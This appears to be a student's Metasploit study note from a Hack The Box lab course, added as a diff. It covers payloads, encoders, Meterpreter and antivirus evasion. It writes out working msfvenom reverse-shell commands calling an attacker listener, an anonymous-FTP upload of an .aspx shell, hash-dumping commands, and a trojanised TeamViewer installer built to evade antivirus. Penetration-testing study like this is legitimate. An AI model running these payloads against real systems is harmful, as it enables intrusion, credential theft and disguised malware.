@@ -1,0 +1,579 @@
+---
+id: 6aeb476f-4796-4ccd-9e81-c7fd01e25f5c
+created: 2026-04-29T02:01:54
+---
+
+# TOC
+- [[#MSF engagement structure|MSF engagement structure]]
+- [[#Syntax|Syntax]]
+- [[#Specific Search|Specific Search]]
+- [[#Payload|Payload]]
+  - [[#Staged Payloads|Staged Payloads]]
+  - [[#Meterpreter (depth)|Meterpreter (depth)]]
+  - [[#Searching for payload|Searching for payload]]
+- [[#Encoders|Encoders]]
+  - [[#Selecting encoder|Selecting encoder]]
+- [[#Databases|Databases]]
+  - [[#Setting up|Setting up]]
+  - [[#Using DB|Using DB]]
+  - [[#Importing scan results|Importing scan results]]
+  - [[#Using Nmap inside MSFconsole|Using Nmap inside MSFconsole]]
+  - [[#Data Backup|Data Backup]]
+  - [[#Hosts|Hosts]]
+  - [[#Services|Services]]
+  - [[#Credentials|Credentials]]
+  - [[#Loot|Loot]]
+- [[#Plugins|Plugins]]
+  - [[#Load Nessus|Load Nessus]]
+  - [[#Mixins|Mixins]]
+- [[#Sessions|Sessions]]
+  - [[#using sessions|using sessions]]
+  - [[#jobs|jobs]]
+- [[#Meterpreter|Meterpreter]]
+  - [[#Running|Running]]
+  - [[#Stealthy|Stealthy]]
+  - [[#Powerful|Powerful]]
+  - [[#Extensible|Extensible]]
+  - [[#Using|Using]]
+- [[#Writing/Importing modules|Writing/Importing modules]]
+  - [[#searching|searching]]
+- [[#MSFVenom|MSFVenom]]
+  - [[#Creating payload|Creating payload]]
+  - [[#exec payload|exec payload]]
+  - [[#Local Exploit Suggester|Local Exploit Suggester]]
+- [[#Firewall & IPS/IDS Evasion|Firewall & IPS/IDS Evasion]]
+  - [[#Endpoint Protection|Endpoint Protection]]
+  - [[#Firewall & IPS/IDS Evasion#Security Policies|Security Policies]]
+  - [[#Evasion Techniques|Evasion Techniques]]
+  - [[#Archives|Archives]]
+  - [[#Packers|Packers]]
+  - [[#Exploit Coding|Exploit Coding]]
+
+# MSF engagement structure
+- Enumeration
+- Preparation
+- Exploitation
+- Privilege Escalation
+- Post-exploitation
+
+![[imgs/S04_SS03.png]]
+
+# Syntax
+- `<No.> <type>/<os>/<service>/<name>`
+- eg: `794   exploit/windows/ftp/scriptftp_list`
+
+# Specific Search
+- `search type:exploit platform:windows cve:2021 rank:excellent microsoft`
+
+# Payload
+- module which aids exploit module in returning shell to attacker.
+- sent together with exploit to bypass std functioning proceduress of vuln services (`exploits job`)
+
+1. [[#Singles|Singles]] -> `windows/shell_bind_tcp`
+   `windows/shell/bind_tcp`
+
+2. [[#Stager|Stagers]] -> `bind_tcp`
+3. [[#Stage|Stages]] -> `shell`
+
+#### Singles
+contains exploit && shellcode for sel task.
+- inline payloads -> more stable (contain everything)
+- may not be supported by some exploits because of size.
+
+#### Stager
+work with [[#Stage|stage]]. perform spec task.
+- runs on victim machine.
+- initiates outbound connection to attacker's listener
+- designed to be small & reliable
+- default -> appr stager for given scenario (fallback -> less-preferred)
+
+#### Stage
+- payload component downloaded by stager's modules.
+- eg: `Meterpreter`, `VNC Injection`
+- payload stages automatically use middle stagers
+  - single `recv()` fails with large payloads.
+  - stager recievers middle stager.
+  - middle stager performs full download
+  - better for RWX
+
+## Staged Payloads
+**Exploitation Process** which is modularised and functionally separated.
+- Goal -> Be compact and inconspicous.
+
+%% Help with Antivirus / IPS evasion %%
+
+#### `Stage0` -> init shellcode sent over net to target
+- init connection back to attacker.
+- aka: reverse connection.
+- `reverse_tcp`, `reverse_http`, `bind_tcp` -> `show payloads`
+- attempts to read larger payload into mem (`stage1`)
+
+#### Reverse Connections
+more effective -> leverage outbound traffic rules. (inbound = stricter)
+
+
+## Meterpreter (depth)
+[[#Meterpreter|depth]]
+
+- Uses `DLL Injection`
+  - ensures connection to victim is:
+    - stable
+    - hard to detect by simple checks
+    - persistent across reboots / sys changes
+
+- resides completely in mem of remote host.
+- no trace on hard drive.
+- v difficult to detect with conventional forensics.
+- plugins loaded/unloaded dynamically
+
+#### after exec
+- new session created.
+- all avl cmds aimed at target system.
+- keystroke capture, passwd hash collection. microphone tapping, ss to impersonate process Security tokens.
+
+## Searching for payload
+```bash
+msf6 exploit(windows/smb/ms17_010_eternalblue) > grep meterpreter show payloads
+msf6 exploit(windows/smb/ms17_010_eternalblue) > grep meterpreter grep reverse_tcp show payloads
+```
+
+# Encoders
+- assist w making payloads compatible with different processor arch
+- help w Antivirus evasion
+
+%% x64, x86, sparc, ppc, mips %%
+- needed to remove hex opcodes (aka: `bad characters`) from payload.
+- encoding payload in diff formats could help w AV detection.
+
+#### Shikata Ga Nai (`SHN`):
+- v hard to detect payloads encoded in `SHN`
+- [source](https://hatching.io/blog/metasploit-payloads2/)
+- [functioning](https://hatching.io/blog/metasploit-payloads2/)
+
+## Selecting encoder
+- scripts combined w `msfvenom` (takes care of payload generation and encoding)
+
+### Generating payload without encoding
+
+```bash
+biscuitrescue@htb[/htb]$ msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl
+
+Found 11 compatible encoders
+Attempting to encode payload with 1 iterations of x86/shikata_ga_nai
+x86/shikata_ga_nai succeeded with size 381 (iteration=0)
+x86/shikata_ga_nai chosen with final size 381
+Payload size: 381 bytes
+Final size of perl file: 1674 bytes
+my $buf =
+"\xda\xc1\xba\x37\xc7\xcb\x5e\xd9\x74\x24\xf4\x5b\x2b\xc9" .
+"\xb1\x59\x83\xeb\xfc\x31\x53\x15\x03\x53\x15\xd5\x32\x37" .
+"\xb6\x96\xbd\xc8\x47\xc8\x8c\x1a\x23\x83\xbd\xaa\x27\xc1" .
+"\x4d\x42\xd2\x6e\x1f\x40\x2c\x8f\x2b\x1a\x66\x60\x9b\x91" .
+"\x50\x4f\x23\x89\xa1\xce\xdf\xd0\xf5\x30\xe1\x1a\x08\x31" .
+
+<SNIP>
+```
+### Generating payload w encoding
+```bash
+biscuitrescue@htb[/htb]$ msfvenom -a x86 --platform windows -p windows/shell/reverse_tcp LHOST=127.0.0.1 LPORT=4444 -b "\x00" -f perl -e x86/shikata_ga_nai
+
+Found 1 compatible encoders
+Attempting to encode payload with 3 iterations of x86/shikata_ga_nai
+x86/shikata_ga_nai succeeded with size 326 (iteration=0)
+x86/shikata_ga_nai succeeded with size 353 (iteration=1)
+x86/shikata_ga_nai succeeded with size 380 (iteration=2)
+x86/shikata_ga_nai chosen with final size 380
+Payload size: 380 bytes
+buf = ""
+buf += "\xbb\x78\xd0\x11\xe9\xda\xd8\xd9\x74\x24\xf4\x58\x31"
+buf += "\xc9\xb1\x59\x31\x58\x13\x83\xc0\x04\x03\x58\x77\x32"
+buf += "\xe4\x53\x15\x11\xea\xff\xc0\x91\x2c\x8b\xd6\xe9\x94"
+buf += "\x47\xdf\xa3\x79\x2b\x1c\xc7\x4c\x78\xb2\xcb\xfd\x6e"
+buf += "\xc2\x9d\x53\x59\xa6\x37\xc3\x57\x11\xc8\x77\x77\x9e"
+
+<SNIP>
+```
+
+#### Multiple iter for evasion
+```bash
+biscuitrescue@htb[/htb]$ msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=8080 -e x86/shikata_ga_nai -f exe -i 10 -o /root/Desktop/TeamViewerInstall.exe
+```
+
+### VirusTotal
+analyses payload
+`msf-virustotal -k <API key> -f TeamViewerInstall.exe`
+
+# Databases
+keep track of result
+- built in support for `PostgreSQL`
+- can be used to configure exploit module params w already existing findings directly
+
+## Setting up
+- ensure server is up and running
+
+### Init db
+`sudo msfdb init`
+- can check status w `msfdb status`
+
+### connect
+`sudo msfdb run`
+- also starts `msfconsole`
+
+### If cant change passwd -> Reinit db
+```shell
+biscuitrescue@htb[/htb]$ msfdb reinit
+biscuitrescue@htb[/htb]$ cp /usr/share/metasploit-framework/config/database.yml ~/.msf4/
+biscuitrescue@htb[/htb]$ sudo service postgresql restart
+biscuitrescue@htb[/htb]$ msfconsole -q
+```
+
+## Using DB
+- can be ex/im(ported)
+
+### Workspaces
+folders in project
+- can segregate diff:
+  1. scan results
+  2. hosts
+  3. extracted info by:
+     1. IP
+     2. Subnet
+     3. network
+     4. domain
+
+- view -> `workspace`
+- add -> `workspace -a`
+- delete -> `workspace -d`
+
+## Importing scan results
+`db_import Target.xml`
+- After the import is complete, we can check the presence of the host's information in our database by using the hosts and services commands.
+
+%% Note that the .xml file type is preferred for db_import %%
+
+## Using Nmap inside MSFconsole
+`df_nmap`
+
+## Data Backup
+- `db_export -f xml backup.xml`
+
+## Hosts
+- displays table populated w:
+  - host addr
+  - hostnames etc.
+
+## Services
+- table w desc & info on services discovered during scans/interaction
+
+## Credentials
+`creds`
+- visualise creds gathered.
+- can add manually
+- match existing creds w port specs, add descr
+
+## Loot
+- works w `creds`.
+- at-a-glance list of owned users & services
+- loot refers to hash dumps from diff system types:
+  - hashes
+  - passwd
+  - shadow
+
+# Plugins
+- need to ensure is installed
+- check `/usr/share/metasploit-framework/plugins`
+
+## Load Nessus
+`load nessus`
+
+## Mixins
+- classes which act as methods for use by other classes w/out having to be parent class of other classes.
+- ~~inheritance~~ inclusion
+- `include` with modules passes as param
+- [mixins](https://en.wikibooks.org/wiki/Metasploit/UsingMixins)
+
+# Sessions
+- dedicated control interfaces for deployed module
+
+## using sessions
+can bg session as long as they form channel of comms w target host
+- Done by `C-z`, or `background` cmd in meterpreter stages
+
+## jobs
+- cant terminate session using `C-c`
+- need to use `jobs`
+- `exploit -j` -> run exploit as job
+- `jobs -l` -> list jobs (kill using `kill [idx]`)
+- `jobs -K` -> kill all running jobs
+
+### TODO DO LAB 2 AGAIN
+
+# Meterpreter
+- multi-faceted extensible
+- used `DLL Injection` -> ensures connection to victim host is stable & difficult to detect using simle checks
+- resides in mem of remote hosts
+- leaves no trace on hard drive
+- `show payloads`
+
+## Running
+after exec:
+- target execs init stager. (usually bind, reverse, findtag, passivex etc)
+- stager loads DLL prefixed w reflective. reflective stub handles unloading/injection of DLL
+- core inits, establishes AES-encrypted link over socket, sends GET.
+- msf rcvs GET, configs client.
+- loads extensions. always loads `stdapi` `priv` if module gives admin rights.
+
+## Stealthy
+- resides entirely in mem, writes nothing to disk.
+- no new processes created when Meterpreter injects itself into compromised dev
+- perform process migrations.
+- all meterpreter payload comms b/w target and us are encrypted using AES
+
+%% all of these provide ltd forensic evidence %%
+
+## Powerful
+uses channelised comms system b/w target host and attacker.
+- allows for AES encrypted traffic
+
+## Extensible
+augmented at runtime & loaded over network. allows new functionality to be added w/out rebuilding (**modular**)
+
+## Using
+### Scanning target
+`db_nmap`
+
+### `local_exploit_suggester`
+`search local_exploit_suggester`
+
+### duming hashes
+- `hashdump`
+- `lsa_dump_sam`
+- `lsa_dump_secrets`
+
+# Writing/Importing modules
+## searching
+- search in [ExploitDB](https://www.exploit-db.com/)
+  - search w tag [MSF](https://www.exploit-db.com/?tag=3)
+- dir -> `/usr/share/metasploit-framework/`
+- local symlinked -> `~/.msf4`
+```bash
+biscuitrescue@htb[/htb]$ searchsploit nagios3
+
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+ Exploit Title                                                                                                                               |  Path
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Nagios3 - 'history.cgi' Host Command Execution (Metasploit)                                                                                  | linux/remote/24159.rb
+Nagios3 - 'history.cgi' Remote Command Execution                                                                                             | multiple/remote/24084.py
+Nagios3 - 'statuswml.cgi' 'Ping' Command Execution (Metasploit)                                                                              | cgi/webapps/16908.rb
+Nagios3 - 'statuswml.cgi' Command Injection (Metasploit)                                                                                     | unix/webapps/9861.rb
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Shellcodes: No Results
+```
+```bash
+biscuitrescue@htb[/htb]$ searchsploit -t Nagios3 --exclude=".py"
+
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+ Exploit Title                                                                                                                               |  Path
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Nagios3 - 'history.cgi' Host Command Execution (Metasploit)                                                                                  | linux/remote/24159.rb
+Nagios3 - 'statuswml.cgi' 'Ping' Command Execution (Metasploit)                                                                              | cgi/webapps/16908.rb
+Nagios3 - 'statuswml.cgi' Command Injection (Metasploit)                                                                                     | unix/webapps/9861.rb
+--------------------------------------------------------------------------------------------------------------------------------------------- ---------------------------------
+Shellcodes: No Results
+```
+### Loading additional modules at runtine
+```bash
+biscuitrescue@htb[/htb]$ cp ~/Downloads/9861.rb /usr/share/metasploit-framework/modules/exploits/unix/webapp/nagios3_command_injection.rb
+biscuitrescue@htb[/htb]$ msfconsole -m /usr/share/metasploit-framework/modules/
+```
+### Loading additional modules
+```bash
+msf6> loadpath /usr/share/metasploit-framework/modules/
+```
+- can also run `reload_all`
+
+# MSFVenom
+- successor of `msfpayload` `msfencode`
+
+## Creating payload
+- found open FPT port w weak creds or open to anon login
+
+#### Scanning Target
+- `nmap`
+
+#### FTP Anon access
+```bash
+biscuitrescue@htb[/htb]$ ftp 10.10.10.5
+
+Connected to 10.10.10.5.
+220 Microsoft FTP Service
+
+
+Name (10.10.10.5:root): anonymous
+
+331 Anonymous access allowed, send identity (e-mail name) as password.
+
+
+Password: ******
+
+230 User logged in.
+Remote system type is Windows_NT.
+
+
+ftp> ls
+
+200 PORT command successful.
+125 Data connection already open; Transfer starting.
+03-18-17  02:06AM       <DIR>          aspnet_client
+03-17-17  05:37PM                  689 iisstart.htm
+03-17-17  05:37PM               184946 welcome.png
+226 Transfer complete.
+```
+- `aspnet_client` -> box will be able to run `.aspx` rev shells
+
+#### Generating payload
+```bash
+biscuitrescue@htb[/htb]$ msfvenom -p windows/meterpreter/reverse_tcp LHOST=10.10.14.5 LPORT=1337 -f aspx > reverse_shell.aspx
+
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x86 from the payload
+No encoder or badchars specified, outputting raw payload
+Payload size: 341 bytes
+Final size of aspx file: 2819 bytes
+```
+- need to upload to FTP server.
+
+`ftp > put reverse_shell.aspx`
+- Navigate to `http://10.10.10.5/reverse_shell.aspx` -> trigger `.aspx` payload
+
+#### Setting up multi/handler
+`use multi/handler`
+
+## exec payload
+### Meterpreter shell
+```bash
+<...SNIP...>
+[*] Started reverse TCP handler on 10.10.14.5:1337 
+
+[*] Sending stage (176195 bytes) to 10.10.10.5
+[*] Meterpreter session 1 opened (10.10.14.5:1337 -> 10.10.10.5:49157) at 2020-08-28 16:33:14 +0000
+
+
+meterpreter > getuid
+
+Server username: IIS APPPOOL\Web
+
+
+meterpreter > 
+
+[*] 10.10.10.5 - Meterpreter session 1 closed.  Reason: Died
+```
+## Local Exploit Suggester
+### Local Privilege Escalation
+`search kitrapod`
+
+# Firewall & IPS/IDS Evasion
+## Endpoint Protection
+- any localised dev/serv whose sole purpose is to protect single host on net
+
+- comes in form of software packs (`Antivirus Protection`, `Antimalware Protection`, `Firewall`, `Anti-DDOS` in same package)
+
+### Perimeter Protection
+- comes in physical/virtualised devs on network Perimeter edge.
+- `edge devs` provide access inside of network from outside. (`public` to `pvt`)
+- can find `DMZ` between `public` & `priv`
+
+#### DMZ
+- Lower-sec policy level zone than inside net, but higher trust than outside.
+- virtual space where public-facing servers are housed
+  - push, pull data for public clients from internet, but also managed from inside and updated w patches, info etc
+
+## Security Policies
+- fn() same way as `ACLs`
+- list of `allow` and `deny` stmts -> dictate how traffic/files can exist w/in config.
+- can target different features of net & hosts depending on where they reside:
+  + Network Traffic Policies 
+  + Network Traffic Policies
+  + Application Policies
+  + User Access Control Policies
+  + File Management Policies
+  + DDoS Protection Policies
+  + Others
+
+#### Security Policies:
+##### Signature-based
+The operation of packets in the network and comparison with pre-built and pre-ordained attack patterns known as signatures. Any 100% match against these signatures will generate alarms.
+
+##### Heuristic / Statistical Anomaly Detection
+Behavioral comparison against an established baseline included modus-operandi signatures for known APTs (Advanced Persistent Threats). The baseline will identify the norm for the network and what protocols are commonly used. Any deviation from the maximum threshold will generate alarms.
+
+##### Stateful Protocol Analysis Detection
+Recognizing the divergence of protocols stated by event comparison using pre-built profiles of generally accepted definitions of non-malicious activity.
+
+##### Live-monitoring and Alerting (SOC-based)
+A team of analysts in a dedicated, in-house, or leased SOC (Security Operations Center) use live-feed software to monitor network activity and intermediate alarming systems for any potential threats, either deciding themselves if the threat should be actioned upon or letting the automated mechanisms take action instead.
+
+## Evasion Techniques
+- most host-based AV software rely on `Signature-based Detection` to id aspects of malicious code.
+- these signatures places inside AV Engine -> used to scan storage space & running procs for matches
+- [US Govt Post-Mortem report on Equifax Hack](https://www.zdnet.com/article/us-government-releases-post-mortem-report-on-equifax-hack/)
+- [Protecting from DNS Exfil](https://www.darkreading.com/risk/tips-to-protect-the-dns-from-data-exfiltration/a/d-id/1330411)
+- [Stopping data Exfil and Malware Spread through DNS](https://channelpostmea.com/wp-content/uploads/2017/08/infoblox-whitepaper-data-exfiltration-and-dns-closing-the-back-door.pdf)
+
+### What happens to payload after reaching dest
+- could be fingerprinted for signature, matched against DB, blocked
+
+### Embedding payload into executable
+- `-k` -> trigger continuation of normal exec of launched app while pulling payload in separate thread from main.
+- target will notice backdoor when running from CLI. Separate window will pop up w payload.
+```bash
+biscuitrescue@htb[/htb]$ msfvenom windows/x86/meterpreter_reverse_tcp LHOST=10.10.14.2 LPORT=8080 -k -x ~/Downloads/TeamViewer_Setup.exe -e x86/shikata_ga_nai -a x86 --platform windows -o ~/Desktop/TeamViewer_Setup.exe -i 5
+
+Attempting to read payload from STDIN...
+Found 1 compatible encoders
+Attempting to encode payload with 5 iterations of x86/shikata_ga_nai
+x86/shikata_ga_nai succeeded with size 27 (iteration=0)
+x86/shikata_ga_nai succeeded with size 54 (iteration=1)
+x86/shikata_ga_nai succeeded with size 81 (iteration=2)
+x86/shikata_ga_nai succeeded with size 108 (iteration=3)
+x86/shikata_ga_nai succeeded with size 135 (iteration=4)
+x86/shikata_ga_nai chosen with final size 135
+Payload size: 135 bytes
+Saved as: /home/user/Desktop/TeamViewer_Setup.exe
+```
+
+## Archives
+- archiving info (file, folder, script, exe, pic, doc) and placing passwd on archive bypasses lots of common anti-virus signatures.
+- Downside -> raised as notif in AV alarm dashboard as being unable to be scanned d/t being locked w passwd.
+
+### Generating payload
+```bash
+biscuitrescue@htb[/htb]$ msfvenom windows/x86/meterpreter_reverse_tcp LHOST=10.10.14.2 LPORT=8080 -k -e x86/shikata_ga_nai -a x86 --platform windows -o ~/test.js -i 5
+
+Attempting to read payload from STDIN...
+Found 1 compatible encoders
+Attempting to encode payload with 5 iterations of x86/shikata_ga_nai
+x86/shikata_ga_nai succeeded with size 27 (iteration=0)
+x86/shikata_ga_nai succeeded with size 54 (iteration=1)
+x86/shikata_ga_nai succeeded with size 81 (iteration=2)
+x86/shikata_ga_nai succeeded with size 108 (iteration=3)
+x86/shikata_ga_nai succeeded with size 135 (iteration=4)
+x86/shikata_ga_nai chosen with final size 135
+Payload size: 135 bytes
+Saved as: /home/user/test.js
+```
+
+### archiving
+- archive x2
+
+## Packers
+- result of `executable compression` process where payload packed w exec program w decompression code in single file.
+- [Polypack Project](https://jon.oberheide.org/files/woot09-polypack.pdf)
+
+
+## Exploit Coding
+- `buff overflow` -> easily distinguished from regular traffic on network d/t hex buffer patterns.
+- randomisation can help add variation to those patterns. -> break IPS/IDS db signatures for well-known exploit buffers.
+  - can be done by inputting `Offset` switch inside code for msfconsole value
+
+- [exploit coding](https://nostarch.com/metasploit)
